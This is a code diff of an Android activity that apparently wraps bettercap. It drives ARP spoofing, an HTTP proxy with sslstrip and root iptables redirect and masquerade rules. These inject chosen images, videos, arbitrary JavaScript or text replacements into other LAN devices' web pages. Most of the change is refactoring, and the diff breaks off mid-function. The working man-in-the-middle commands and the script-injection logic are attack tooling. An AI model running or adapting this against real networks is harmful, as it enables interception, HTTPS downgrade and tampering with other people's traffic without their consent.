@@ -70,28 +70,21 @@ class MainActivity : AppCompatActivity() {
     private lateinit var replaceDir: File
     private var replaceActive: Boolean = false
     private var replaceMode: String = ""
-
     private var scriptDialogEditText: EditText? = null
 
     private val pickImageLauncher =
         registerForActivityResult(ActivityResultContracts.OpenDocument()) { uri: Uri? ->
-            if (uri != null) {
-                Thread { handlePickedFile(uri, "repl_image", "image") }.start()
-            }
+            if (uri != null) Thread { handlePickedFile(uri, "repl_image", "image") }.start()
         }
 
     private val pickVideoLauncher =
         registerForActivityResult(ActivityResultContracts.OpenDocument()) { uri: Uri? ->
-            if (uri != null) {
-                Thread { handlePickedFile(uri, "repl_video", "video") }.start()
-            }
+            if (uri != null) Thread { handlePickedFile(uri, "repl_video", "video") }.start()
         }
 
     private val pickScriptLauncher =
         registerForActivityResult(ActivityResultContracts.OpenDocument()) { uri: Uri? ->
-            if (uri != null) {
-                Thread { handlePickedScript(uri) }.start()
-            }
+            if (uri != null) Thread { handlePickedScript(uri) }.start()
         }
 
     @SuppressLint("SetJavaScriptEnabled")
@@ -364,21 +357,15 @@ class MainActivity : AppCompatActivity() {
             addRow(
                 "\u2715",
                 "Desativar substituicao",
-                "Parar http.proxy e arp.spoof.",
+                "Parar http.proxy, arp.spoof e regras iptables.",
                 Color.parseColor("#FF5555")
             ) {
                 deactivateReplace()
             }
         }
 
-        val scroll = ScrollView(this).apply {
-            addView(root)
-        }
-
-        val dialog = AlertDialog.Builder(this)
-            .setView(scroll)
-            .create()
-        dialog.show()
+        val scroll = ScrollView(this).apply { addView(root) }
+        AlertDialog.Builder(this).setView(scroll).create().show()
     }
 
     private fun launchImageReplacement(targetIp: String?) {
@@ -431,14 +418,9 @@ class MainActivity : AppCompatActivity() {
                 root.addView(subtitle)
 
                 val scroll = ScrollView(this).apply {
-                    layoutParams = LinearLayout.LayoutParams(
-                        ViewGroup.LayoutParams.MATCH_PARENT,
-                        dp(300)
-                    )
+                    layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(300))
                 }
-                val listLayout = LinearLayout(this).apply {
-                    orientation = LinearLayout.VERTICAL
-                }
+                val listLayout = LinearLayout(this).apply { orientation = LinearLayout.VERTICAL }
                 scroll.addView(listLayout)
 
                 var dialogRef: AlertDialog? = null
@@ -447,7 +429,8 @@ class MainActivity : AppCompatActivity() {
                     val row = LinearLayout(this).apply {
                         orientation = LinearLayout.VERTICAL
                         isClickable = true
-                        setPadding(dp(8), dp(10), dp(8), dp(10))
+                        setFocusable = true
+                        setPadding(dp(10), dp(12), dp(10), dp(12))
                     }
                     try {
                         val outValue = TypedValue()
@@ -488,7 +471,7 @@ class MainActivity : AppCompatActivity() {
 
                 if (hosts.isEmpty()) {
                     val emptyView = TextView(this).apply {
-                        text = "Nenhum host IPv4 encontrado na aba LAN.\nAtive o net.probe/recon na aba LAN e tente novamente."
+                        text = "Nenhum host IPv4 encontrado.\nAtive net.probe/net.recon na aba LAN e tente novamente."
                         setTextColor(Color.parseColor("#FFAA00"))
                         textSize = 13f
                         setPadding(dp(8), dp(12), dp(8), dp(8))
@@ -576,9 +559,7 @@ class MainActivity : AppCompatActivity() {
 
         val pickBtn = Button(this).apply {
             text = "Escolher arquivo .js"
-            setOnClickListener {
-                pickScriptLauncher.launch(arrayOf("*/*"))
-            }
+            setOnClickListener { pickScriptLauncher.launch(arrayOf("*/*")) }
         }
         layout.addView(pickBtn)
 
@@ -765,12 +746,11 @@ class MainActivity : AppCompatActivity() {
             root.addView(row)
         }
 
-        val builder = AlertDialog.Builder(this)
+        val dialog = AlertDialog.Builder(this)
             .setView(scrollContainer)
             .setNegativeButton("CANCELAR", null)
             .setPositiveButton("OK", null)
-
-        val dialog = builder.create()
+            .create()
 
         dialog.setOnShowListener {
             val okBtn = dialog.getButton(DialogInterface.BUTTON_POSITIVE)
@@ -1043,11 +1023,7 @@ class MainActivity : AppCompatActivity() {
                 var repl = PAIRS[i][1];
                 if (!orig) continue;
                 var re = null;
-                try {
-                  re = new RegExp(orig, 'g');
-                } catch(e2) {
-                  re = null;
-                }
+                try { re = new RegExp(orig, 'g'); } catch(e2) { re = null; }
                 RES.push({ orig: orig, repl: repl, re: re });
               }
               function applyRules(str){
@@ -1056,11 +1032,8 @@ class MainActivity : AppCompatActivity() {
                 for (var i = 0; i < RES.length; i++) {
                   var r = RES[i];
                   try {
-                    if (r.re) {
-                      out = out.replace(r.re, r.repl);
-                    } else {
-                      out = out.split(r.orig).join(r.repl);
-                    }
+                    if (r.re) out = out.replace(r.re, r.repl);
+                    else out = out.split(r.orig).join(r.repl);
                   } catch(e) {}
                 }
                 return out;
@@ -1102,9 +1075,6 @@ class MainActivity : AppCompatActivity() {
                 throw RuntimeException("Nao foi possivel iniciar servidor de midia")
             }
             val ip = getLocalIpAddress()
-            if (ip == "127.0.0.1") {
-                Log.w(TAG, "IP local nao detectado (127.0.0.1); midia pode nao carregar no alvo")
-            }
             val baseUrl = "http://$ip:$mediaServerPort"
             val injectHtml: String = when (mode) {
                 "image" -> {
@@ -1124,8 +1094,7 @@ class MainActivity : AppCompatActivity() {
                 "script" -> {
                     val f = File(replaceDir, "repl_script.js")
                     if (!f.exists()) throw RuntimeException("Escolha ou digite um script JS")
-                    val code = f.readText(Charsets.UTF_8)
-                    "<script>\n" + sanitizeInlineScript(code) + "\n</script>"
+                    "<script>\n" + sanitizeInlineScript(f.readText(Charsets.UTF_8)) + "\n</script>"
                 }
                 "custom" -> {
                     val pairs = prefs.getString("custom_pairs", "") ?: ""
@@ -1212,8 +1181,8 @@ class MainActivity : AppCompatActivity() {
             sendBettercapCommand("set http.proxy.script /data/local/tmp/replace.js")
             sendBettercapCommand("set http.proxy.sslstrip true")
             sendBettercapCommand("http.proxy off")
-            sendBettercapCommand("http.proxy on")
             sendBettercapCommand("arp.spoof off")
+            sendBettercapCommand("http.proxy on")
             sendBettercapCommand("arp.spoof on")
 
             val fwCmd = """
@@ -1221,8 +1190,12 @@ class MainActivity : AppCompatActivity() {
                 echo 1 > /proc/sys/net/ipv4/ip_forward 2>/dev/null || true;
                 echo 0 > /proc/sys/net/ipv4/conf/all/rp_filter 2>/dev/null || true;
                 echo 0 > /proc/sys/net/ipv4/conf/default/rp_filter 2>/dev/null || true;
-                iptables -t nat -D PREROUTING -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
-                iptables -t nat -A PREROUTING -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
+                IFACE=${'$'}(ip route 2>/dev/null | awk '/^default/ {print ${'$'}5; exit}');
+                [ -z "${'$'}IFACE" ] && IFACE=eth0;
+                iptables -t nat -D PREROUTING -i ${'$'}IFACE -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
+                iptables -t nat -A PREROUTING -i ${'$'}IFACE -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
+                iptables -t nat -D POSTROUTING -o ${'$'}IFACE -j MASQUERADE 2>/dev/null || true;
+                iptables -t nat -A POSTROUTING -o ${'$'}IFACE -j MASQUERADE 2>/dev/null || true;
                 iptables -D FORWARD -j bc_mitm 2>/dev/null || true;
                 iptables -F bc_mitm 2>/dev/null || true;
                 iptables -X bc_mitm 2>/dev/null || true;
@@ -1250,22 +1223,31 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
+    private fun cleanupIptables() {
+        try {
+            val cleanupCmd = """
+                export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:${'$'}PATH;
+                IFACE=${'$'}(ip route 2>/dev/null | awk '/^default/ {print ${'$'}5; exit}');
+                [ -z "${'$'}IFACE" ] && IFACE=eth0;
+                iptables -t nat -D PREROUTING -i ${'$'}IFACE -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
+                iptables -t nat -D POSTROUTING -o ${'$'}IFACE -j MASQUERADE 2>/dev/null || true;
+                iptables -D FORWARD -j bc_mitm 2>/dev/null || true;
+                iptables -F bc_mitm 2>/dev/null || true;
+                iptables -X bc_mitm 2>/dev/null || true;
+            """.trimIndent()
+            trySuCommand(cleanupCmd)
+        } catch (_: Throwable) {}
+    }
+
     private fun deactivateReplace() {
         Thread {
             try {
                 sendBettercapCommand("http.proxy off")
                 sendBettercapCommand("arp.spoof off")
-                val cleanupCmd = """
-                    export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:${'$'}PATH;
-                    iptables -t nat -D PREROUTING -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
-                    iptables -D FORWARD -j bc_mitm 2>/dev/null || true;
-                    iptables -F bc_mitm 2>/dev/null || true;
-                    iptables -X bc_mitm 2>/dev/null || true;
-                """.trimIndent()
-                trySuCommand(cleanupCmd)
             } catch (t: Throwable) {
                 Log.w(TAG, "Erro ao desativar replace: ${t.message}")
             }
+            cleanupIptables()
             replaceActive = false
             replaceMode = ""
             prefs.edit().putBoolean("active", false).putString("mode", "").apply()
@@ -1332,21 +1314,18 @@ class MainActivity : AppCompatActivity() {
             layoutParams = LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT,
                 ViewGroup.LayoutParams.WRAP_CONTENT
-            ).apply {
-                topMargin = (16 * density).toInt()
-            }
+            ).apply { topMargin = (16 * density).toInt() }
         }
 
         layout.addView(updateStatusText)
         layout.addView(updateProgressBar)
 
-        val builder = AlertDialog.Builder(this)
+        val dialog = AlertDialog.Builder(this)
             .setTitle("Atualizacao de APK")
             .setView(layout)
             .setCancelable(false)
             .setPositiveButton("OK", null)
-
-        val dialog = builder.create()
+            .create()
         dialog.setOnShowListener {
             val ok = dialog.getButton(DialogInterface.BUTTON_POSITIVE)
             if (ok != null) {
@@ -1368,56 +1347,32 @@ class MainActivity : AppCompatActivity() {
             if (isFinishing || isDestroyed) return@runOnUiThread
             val dialog = updateDialog ?: return@runOnUiThread
             if (!dialog.isShowing) {
-                try {
-                    dialog.show()
-                } catch (_: Throwable) {
-                    return@runOnUiThread
-                }
+                try { dialog.show() } catch (_: Throwable) { return@runOnUiThread }
             }
             updateStatusText?.text = message
             updateProgressBar?.apply {
                 isIndeterminate = indeterminate
-                if (!indeterminate && percent != null) {
-                    progress = percent.coerceIn(0, 100)
-                }
+                if (!indeterminate && percent != null) progress = percent.coerceIn(0, 100)
             }
             val ok = dialog.getButton(DialogInterface.BUTTON_POSITIVE)
-            if (ok != null) {
-                ok.isEnabled = enableOk
-            }
-            if (enableOk) {
-                dialog.setCancelable(true)
-            }
+            if (ok != null) ok.isEnabled = enableOk
+            if (enableOk) dialog.setCancelable(true)
         }
     }
 
     private fun launchSystemInstaller(apkFile: File) {
         runOnUiThread {
             try {
-                val uri: Uri = FileProvider.getUriForFile(
-                    this,
-                    "$packageName.fileprovider",
-                    apkFile
-                )
+                val uri: Uri = FileProvider.getUriForFile(this, "$packageName.fileprovider", apkFile)
                 val intent = Intent(Intent.ACTION_VIEW).apply {
                     setDataAndType(uri, "application/vnd.android.package-archive")
                     addFlags(Intent.FLAG_GRANT_READ_URI_PERMISSION)
                     addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
                 }
                 startActivity(intent)
-                updateDialogUi(
-                    100,
-                    "Instalador do Android aberto.\nConfirme a instalacao na tela.",
-                    enableOk = true,
-                    indeterminate = false
-                )
+                updateDialogUi(100, "Instalador do Android aberto.\nConfirme a instalacao na tela.", true, false)
             } catch (t: Throwable) {
-                updateDialogUi(
-                    null,
-                    "Falha ao abrir instalador:\n${t.message ?: "Erro desconhecido"}",
-                    enableOk = true,
-                    indeterminate = false
-                )
+                updateDialogUi(null, "Falha ao abrir instalador:\n${t.message ?: "Erro desconhecido"}", true, false)
             }
         }
     }
@@ -1425,9 +1380,7 @@ class MainActivity : AppCompatActivity() {
     private fun performApkUpdateCheck() {
         try {
             updateDialogUi(null, "Consultando GitHub (releases/latest)...", indeterminate = true)
-
-            val apiUrl = URL("https://api.github.com/repos/fabinhojcr/bettercap/releases/latest")
-            val conn = (apiUrl.openConnection() as HttpURLConnection).apply {
+            val conn = (URL("https://api.github.com/repos/fabinhojcr/bettercap/releases/latest").openConnection() as HttpURLConnection).apply {
                 requestMethod = "GET"
                 setRequestProperty("User-Agent", "BettercapAndroidPort")
                 setRequestProperty("Accept", "application/vnd.github+json")
@@ -1435,13 +1388,9 @@ class MainActivity : AppCompatActivity() {
                 readTimeout = 20000
             }
             val code = conn.responseCode
-            val body = (if (code in 200..299) conn.inputStream else conn.errorStream)
-                ?.bufferedReader()?.use { it.readText() } ?: ""
+            val body = (if (code in 200..299) conn.inputStream else conn.errorStream)?.bufferedReader()?.use { it.readText() } ?: ""
             conn.disconnect()
-
-            if (code !in 200..299) {
-                throw RuntimeException("GitHub API HTTP $code")
-            }
+            if (code !in 200..299) throw RuntimeException("GitHub API HTTP $code")
 
             val json = JSONObject(body)
             val tagName = json.optString("tag_name", "")
@@ -1460,40 +1409,21 @@ class MainActivity : AppCompatActivity() {
                     }
                 }
             }
-            if (downloadUrl.isEmpty()) {
-                throw RuntimeException("Nenhum APK encontrado na release '$tagName'")
-            }
+            if (downloadUrl.isEmpty()) throw RuntimeException("Nenhum APK encontrado na release '$tagName'")
 
             val regex = Regex("(\\d+)")
-            val remoteBuildFromName = regex.find(releaseName)?.groupValues?.get(1)?.toLongOrNull() ?: 0L
-            val remoteBuildFromTag = regex.find(tagName)?.groupValues?.get(1)?.toLongOrNull() ?: 0L
-            val remoteBuild = if (remoteBuildFromName > 0) remoteBuildFromName else remoteBuildFromTag
-
+            val remoteBuild = regex.find(releaseName)?.groupValues?.get(1)?.toLongOrNull()
+                ?: regex.find(tagName)?.groupValues?.get(1)?.toLongOrNull() ?: 0L
             val pInfo = packageManager.getPackageInfo(packageName, 0)
-            val currentCode = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
-                pInfo.longVersionCode
-            } else {
-                @Suppress("DEPRECATION")
-                pInfo.versionCode.toLong()
+            val currentCode = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) pInfo.longVersionCode else {
+                @Suppress("DEPRECATION") pInfo.versionCode.toLong()
             }
 
-            updateDialogUi(
-                null,
-                "Instalado: build $currentCode\nGitHub: $remoteBuild ($releaseName)\nVerificando atualizacoes...",
-                indeterminate = true
-            )
-
+            updateDialogUi(null, "Instalado: build $currentCode\nGitHub: $remoteBuild ($releaseName)", indeterminate = true)
             if (remoteBuild > 0L && remoteBuild <= currentCode) {
-                updateDialogUi(
-                    100,
-                    "Sem atualizacoes.\nInstalado: build $currentCode\nGitHub: $remoteBuild ($releaseName)",
-                    enableOk = true,
-                    indeterminate = false
-                )
+                updateDialogUi(100, "Sem atualizacoes.\nInstalado: $currentCode\nGitHub: $remoteBuild ($releaseName)", true, false)
                 return
             }
-
-            updateDialogUi(0, "Baixando $releaseName ($fileName)...", indeterminate = true)
 
             val apkFile = File(filesDir, "update.apk")
             if (apkFile.exists()) apkFile.delete()
@@ -1505,7 +1435,6 @@ class MainActivity : AppCompatActivity() {
                 readTimeout = 120000
                 instanceFollowRedirects = true
             }
-
             dlConn.inputStream.use { inp ->
                 FileOutputStream(apkFile).use { out ->
                     val totalBytes = dlConn.contentLengthLong
@@ -1513,104 +1442,46 @@ class MainActivity : AppCompatActivity() {
                     var downloaded = 0L
                     var lastUpdateTime = 0L
                     var lastPercent = -1
-
                     while (true) {
                         val n = inp.read(buf)
                         if (n <= 0) break
                         out.write(buf, 0, n)
                         downloaded += n
-
                         val now = System.currentTimeMillis()
                         if (totalBytes > 0) {
                             val percent = ((downloaded * 100) / totalBytes).toInt().coerceIn(0, 100)
                             if (percent != lastPercent && (now - lastUpdateTime >= 150 || percent == 100)) {
                                 lastPercent = percent
                                 lastUpdateTime = now
-                                val dlMb = downloaded / (1024.0 * 1024.0)
-                                val totMb = totalBytes / (1024.0 * 1024.0)
-                                val msg = String.format(
-                                    Locale.getDefault(),
-                                    "Baixando %s...\n%.1f MB / %.1f MB (%d%%)",
-                                    releaseName, dlMb, totMb, percent
-                                )
+                                val msg = String.format(Locale.getDefault(), "Baixando %s...\n%.1f MB / %.1f MB (%d%%)", releaseName, downloaded / 1048576.0, totalBytes / 1048576.0, percent)
                                 updateDialogUi(percent, msg, indeterminate = false)
-                            }
-                        } else {
-                            if (now - lastUpdateTime >= 250) {
-                                lastUpdateTime = now
-                                val dlMb = downloaded / (1024.0 * 1024.0)
-                                val msg = String.format(
-                                    Locale.getDefault(),
-                                    "Baixando %s...\n%.1f MB baixados",
-                                    releaseName, dlMb
-                                )
-                                updateDialogUi(null, msg, indeterminate = true)
                             }
                         }
                     }
-
-                    if (totalBytes > 0 && lastPercent < 100) {
-                        updateDialogUi(100, "Download concluido.", indeterminate = false)
-                    }
+                    if (totalBytes > 0 && lastPercent < 100) updateDialogUi(100, "Download concluido.", indeterminate = false)
                 }
             }
             dlConn.disconnect()
 
-            updateDialogUi(
-                100,
-                "Download concluido.\nPreparando instalacao...",
-                enableOk = false,
-                indeterminate = false
-            )
+            updateDialogUi(100, "Download concluido.\nPreparando instalacao...", false, false)
 
             val rootOk = trySuCommand("id").ok
             if (rootOk) {
-                updateDialogUi(
-                    null,
-                    "Instalando via root (pm install -r)...",
-                    enableOk = false,
-                    indeterminate = true
-                )
-                val res = trySuCommand(
-                    "cp \"${apkFile.absolutePath}\" /data/local/tmp/update.apk && " +
-                    "chmod 644 /data/local/tmp/update.apk && " +
-                    "pm install -r /data/local/tmp/update.apk"
-                )
+                updateDialogUi(null, "Instalando via root (pm install -r)...", false, true)
+                val res = trySuCommand("cp \"${apkFile.absolutePath}\" /data/local/tmp/update.apk && chmod 644 /data/local/tmp/update.apk && pm install -r /data/local/tmp/update.apk")
                 if (res.ok) {
-                    val outTrim = res.output.trim()
-                    val extra = if (outTrim.isNotEmpty()) "\n$outTrim" else ""
-                    updateDialogUi(
-                        100,
-                        "Instalacao concluida via root!$extra\nFeche e abra o app para usar a nova versao.",
-                        enableOk = true,
-                        indeterminate = false
-                    )
+                    updateDialogUi(100, "Instalacao concluida via root!\nFeche e abra o app.", true, false)
                 } else {
-                    updateDialogUi(
-                        null,
-                        "Falha ao instalar via root:\n${res.output.trim().take(300)}\nAbrindo instalador do Android...",
-                        enableOk = false,
-                        indeterminate = false
-                    )
+                    updateDialogUi(null, "Falha ao instalar via root.\nAbrindo instalador...", false, false)
                     launchSystemInstaller(apkFile)
                 }
             } else {
-                updateDialogUi(
-                    100,
-                    "Download concluido.\nAbrindo instalador do Android...",
-                    enableOk = false,
-                    indeterminate = false
-                )
+                updateDialogUi(100, "Download concluido.\nAbrindo instalador...", false, false)
                 launchSystemInstaller(apkFile)
             }
         } catch (t: Throwable) {
             Log.e(TAG, "Erro na atualizacao APK", t)
-            updateDialogUi(
-                null,
-                "Erro ao verificar/baixar atualizacao:\n${t.message ?: "Erro desconhecido"}",
-                enableOk = true,
-                indeterminate = false
-            )
+            updateDialogUi(null, "Erro ao verificar/baixar atualizacao:\n${t.message ?: "Erro desconhecido"}", true, false)
         } finally {
             updateInProgress = false
         }
@@ -1619,26 +1490,16 @@ class MainActivity : AppCompatActivity() {
     data class SuResult(val ok: Boolean, val binary: String, val exit: Int, val output: String)
 
     private fun trySuCommand(cmd: String): SuResult {
-        val candidates = listOf(
-            "/system/bin/su",
-            "/system/xbin/su",
-            "/sbin/su",
-            "/su/bin/su",
-            "/debug_ramdisk/su",
-            "su"
-        )
+        val candidates = listOf("/system/bin/su", "/system/xbin/su", "/sbin/su", "/su/bin/su", "/debug_ramdisk/su", "su")
         var last = SuResult(false, "", -1, "nenhum su encontrado")
         for (bin in candidates) {
             try {
-                val proc = ProcessBuilder(bin, "-c", cmd)
-                    .redirectErrorStream(true)
-                    .start()
+                val proc = ProcessBuilder(bin, "-c", cmd).redirectErrorStream(true).start()
                 val out = proc.inputStream.bufferedReader().readText()
                 val exit = proc.waitFor()
                 last = SuResult(exit == 0, bin, exit, out)
                 if (exit == 0) return last
-            } catch (_: Throwable) {
-            }
+            } catch (_: Throwable) {}
         }
         return last
     }
@@ -1650,21 +1511,17 @@ class MainActivity : AppCompatActivity() {
         sb.appendLine("Android: " + Build.VERSION.RELEASE + " (SDK " + Build.VERSION.SDK_INT + ")")
         sb.appendLine("IP local: " + getLocalIpAddress())
         sb.appendLine("Media server port: " + mediaServerPort)
-
         sb.appendLine()
         sb.appendLine("== TESTE DE SU ==")
         val idRes = trySuCommand("id")
         sb.appendLine("binario usado: " + idRes.binary)
         sb.appendLine("exit: " + idRes.exit)
         sb.appendLine("saida: " + idRes.output.trim())
-
         sb.appendLine()
         sb.appendLine("== COMANDO DIAGNOSTICO ==")
         val diagCmd = "export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:\$PATH; " +
                 "echo '--- id ---'; id; " +
                 "echo '--- uname ---'; uname -a; " +
-                "echo '--- mount local/tmp ---'; mount | grep local/tmp; " +
-                "echo '--- ls bettercap ---'; ls -la /data/local/tmp/bettercap 2>&1; " +
                 "echo '--- ls replace.js ---'; ls -la /data/local/tmp/replace.js 2>&1; " +
                 "echo '--- ip_forward ---'; cat /proc/sys/net/ipv4/ip_forward; " +
                 "echo '--- iptables nat ---'; iptables -t nat -L PREROUTING -n 2>&1 | head -20; " +
@@ -1675,7 +1532,6 @@ class MainActivity : AppCompatActivity() {
         val diagRes = trySuCommand(diagCmd)
         sb.appendLine("binario: " + diagRes.binary + " exit: " + diagRes.exit)
         sb.appendLine(diagRes.output.trim())
-
         if (lastStartupError.isNotEmpty()) {
             sb.appendLine()
             sb.appendLine("== ULTIMO ERRO DO APP ==")
@@ -1693,19 +1549,6 @@ class MainActivity : AppCompatActivity() {
             try { mediaServer?.stop() } catch (_: Throwable) {}
         }
         super.onDestroy()
-    }
-
-    private fun cleanupIptables() {
-        try {
-            val cleanupCmd = """
-                export PATH=/system/bin:/system/xbin:/vendor/bin:/sbin:/usr/sbin:/usr/bin:${'$'}PATH;
-                iptables -t nat -D PREROUTING -p tcp --dport 80 -j REDIRECT --to-port 8080 2>/dev/null || true;
-                iptables -D FORWARD -j bc_mitm 2>/dev/null || true;
-                iptables -F bc_mitm 2>/dev/null || true;
-                iptables -X bc_mitm 2>/dev/null || true;
-            """.trimIndent()
-            trySuCommand(cleanupCmd)
-        } catch (_: Throwable) {}
     }
 
     private fun stopBettercap() {
@@ -1744,11 +1587,8 @@ class MainActivity : AppCompatActivity() {
                     var a = li.querySelector('a');
                     if (!a) return;
                     a.setAttribute('data-state', active ? 'on' : 'off');
-                    if (active) {
-                        if (a.classList) a.classList.add('bc-extra-on');
-                    } else {
-                        if (a.classList) a.classList.remove('bc-extra-on');
-                    }
+                    if (active) { if (a.classList) a.classList.add('bc-extra-on'); }
+                    else { if (a.classList) a.classList.remove('bc-extra-on'); }
                 };
                 if (document.getElementById('android-close-btn') === null) {
                     var btn=document.createElement('button');
@@ -1763,19 +1603,11 @@ class MainActivity : AppCompatActivity() {
                 window.__bcUpdateHooked = true;
                 var origOpen = XMLHttpRequest.prototype.open;
                 var origSend = XMLHttpRequest.prototype.send;
-                XMLHttpRequest.prototype.open = function(method, url) {
-                    this.__bcMethod = method;
-                    this.__bcUrl = url;
-                    return origOpen.apply(this, arguments);
-                };
+                XMLHttpRequest.prototype.open = function(method, url) { this.__m = method; this.__u = url; return origOpen.apply(this, arguments); };
                 XMLHttpRequest.prototype.send = function(body) {
                     try {
-                        if (this.__bcMethod && String(this.__bcMethod).toUpperCase() === 'POST'
-                            && this.__bcUrl && String(this.__bcUrl).indexOf('/api/session') !== -1
-                            && body && String(body).indexOf('update.check') !== -1) {
-                            if (window.Android && Android.checkForApkUpdate) {
-                                Android.checkForApkUpdate();
-                            }
+                        if (this.__m && String(this.__m).toUpperCase() === 'POST' && this.__u && String(this.__u).indexOf('/api/session') !== -1 && body && String(body).indexOf('update.check') !== -1) {
+                            if (window.Android && Android.checkForApkUpdate) Android.checkForApkUpdate();
                         }
                     } catch(e) {}
                     return origSend.apply(this, arguments);
@@ -1787,414 +1619,503 @@ class MainActivity : AppCompatActivity() {
                             var url = typeof input === 'string' ? input : (input && input.url) || '';
                             var body = init && init.body ? String(init.body) : '';
                             if (url.indexOf('/api/session') !== -1 && body.indexOf('update.check') !== -1) {
-                                if (window.Android && Android.checkForApkUpdate) {
-                                    Android.checkForApkUpdate();
-                                }
+                                if (window.Android && Android.checkForApkUpdate) Android.checkForApkUpdate();
                             }
                         } catch(e) {}
                         return origFetch.apply(this, arguments);
                     };
                 }
-
-                function sendCommand(cmd) {
-                    var auth = 'Basic ' + btoa('user:pass');
+                function sendCmd(cmd) {
                     fetch('http://127.0.0.1:8081/api/session', {
                         method: 'POST',
-                        headers: {
-                            'Content-Type': 'application/json',
-                            'Authorization': auth
-                        },
+                        headers: { 'Content-Type': 'application/json', 'Authorization': 'Basic ' + btoa('user:pass') },
                         body: JSON.stringify({ cmd: cmd })
-                    }).then(function(r){ return r.text(); })
-                      .then(function(t){ console.log('CMD: ' + t); })
-                      .catch(function(e){ console.error('CMD erro: ' + e); });
+                    }).catch(function(){});
                 }
-
-                function injectStyle() {
-                    if (document.getElementById('bc-extra-style')) return;
+                if (!document.getElementById('bc-extra-style')) {
                     var st = document.createElement('style');
                     st.id = 'bc-extra-style';
                     st.textContent =
-                        '.bc-extra-on { color: #4da6ff !important; } ' +
-                        '.bc-extra-on i { color: #4da6ff !important; } ' +
+                        '.bc-extra-on { color: #4da6ff !important; } .bc-extra-on i { color: #4da6ff !important; } ' +
                         'ui-main-header ul.navbar-nav { flex-wrap: wrap !important; } ' +
-                        'ui-main-header ul.navbar-nav li.nav-item { position: relative !important; } ' +
-                        'ui-main-header ul.navbar-nav li.nav-item > a.nav-link { ' +
-                        '  display: flex !important; flex-direction: column !important; ' +
-                        '  align-items: center !important; justify-content: flex-start !important; ' +
-                        '  text-align: center !important; padding: 4px 5px !important; ' +
-                        '  min-width: 50px !important; height: auto !important; line-height: 1.15 !important; ' +
-                        '} ' +
-                        'ui-main-header ul.navbar-nav li.nav-item > a.nav-link > i { ' +
-                        '  margin: 0 0 3px 0 !important; font-size: 18px !important; display: inline-block !important; ' +
-                        '} ' +
-                        'ui-main-header ul.navbar-nav li.nav-item > a.nav-link .nav-text { ' +
-                        '  display: block !important; visibility: visible !important; opacity: 1 !important; ' +
-                        '  font-size: 10px !important; line-height: 1.1 !important; color: inherit !important; ' +
-                        '  margin: 0 !important; padding: 0 !important; white-space: nowrap !important; ' +
-                        '}';
+                        'ui-main-header ul.navbar-nav li.nav-item > a.nav-link { display: flex !important; flex-direction: column !important; align-items: center !important; justify-content: flex-start !important; text-align: center !important; padding: 4px 5px !important; min-width: 50px !important; height: auto !important; line-height: 1.15 !important; } ' +
+                        'ui-main-header ul.navbar-nav li.nav-item > a.nav-link > i { margin: 0 0 3px 0 !important; font-size: 18px !important; display: inline-block !important; } ' +
+                        'ui-main-header ul.navbar-nav li.nav-item > a.nav-link .nav-text { display: block !important; visibility: visible !important; opacity: 1 !important; font-size: 10px !important; line-height: 1.1 !important; color: inherit !important; margin: 0 !important; padding: 0 !important; white-space: nowrap !important; }';
                     document.head.appendChild(st);
                 }
-
-                function removeOldExtras() {
-                    var oldSpan = document.getElementById('bc-extra-buttons');
-                    if (oldSpan && oldSpan.parentNode) oldSpan.parentNode.removeChild(oldSpan);
-                    var olds = document.querySelectorAll('li[data-bc-extra]');
-                    for (var i = 0; i < olds.length; i++) {
-                        if (olds[i].getAttribute('data-bc-extra') !== 'v5') {
-                            if (olds[i].parentNode) olds[i].parentNode.removeChild(olds[i]);
-                        }
-                    }
+                function txt(el) {
+                    if (!el) return '';
+                    var c = el.cloneNode(true);
+                    var bs = c.querySelectorAll('.badge, .badge-pill, [class*="badge"]');
+                    for (var i=0; i<bs.length; i++) if (bs[i].parentNode) bs[i].parentNode.removeChild(bs[i]);
+                    var is = c.querySelectorAll('i');
+                    for (var j=0; j<is.length; j++) if (is[j].parentNode) is[j].parentNode.removeChild(is[j]);
+                    return (c.textContent || '').trim();
                 }
-
-                function findTargetNav(header) {
-                    var navs = header.querySelectorAll('ul.navbar-nav');
-                    var best = null;
-                    for (var i = 0; i < navs.length; i++) {
-                        if ((navs[i].textContent || '').indexOf('Advanced') !== -1 ||
-                            (navs[i].innerHTML || '').indexOf('fa-cogs') !== -1 ||
-                            (navs[i].innerHTML || '').indexOf('fa-cog') !== -1) {
-                            return navs[i];
-                        }
-                        if (!best || navs[i].querySelectorAll('li').length > best.querySelectorAll('li').length) {
-                            best = navs[i];
-                        }
-                    }
-                    return best;
-                }
-
-                function findAdvancedLi(nav) {
-                    var lis = nav.querySelectorAll('li');
-                    for (var i = 0; i < lis.length; i++) {
-                        var t = (lis[i].textContent || '').trim();
-                        var html = lis[i].innerHTML || '';
-                        if (t.indexOf('Advanced') !== -1 || html.indexOf('fa-cog') !== -1) return lis[i];
-                    }
-                    return null;
-                }
-
-                function getLiLabel(li) {
-                    var a = li.querySelector('a') || li;
-                    var nt = a.querySelector('.nav-text');
-                    if (nt && (nt.textContent || '').trim().length > 0) return (nt.textContent || '').trim();
-                    var spans = a.querySelectorAll('span');
-                    for (var i = 0; i < spans.length; i++) {
-                        var sp = spans[i];
-                        if (sp.className && String(sp.className).indexOf('badge') !== -1) continue;
-                        if (sp.querySelector('i')) continue;
-                        var t = (sp.textContent || '').trim();
-                        if (t) return t;
-                    }
-                    var clone = li.cloneNode(true);
-                    var badges = clone.querySelectorAll('.badge, .badge-pill, [class*="badge"]');
-                    for (var b = 0; b < badges.length; b++) {
-                        if (badges[b].parentNode) badges[b].parentNode.removeChild(badges[b]);
-                    }
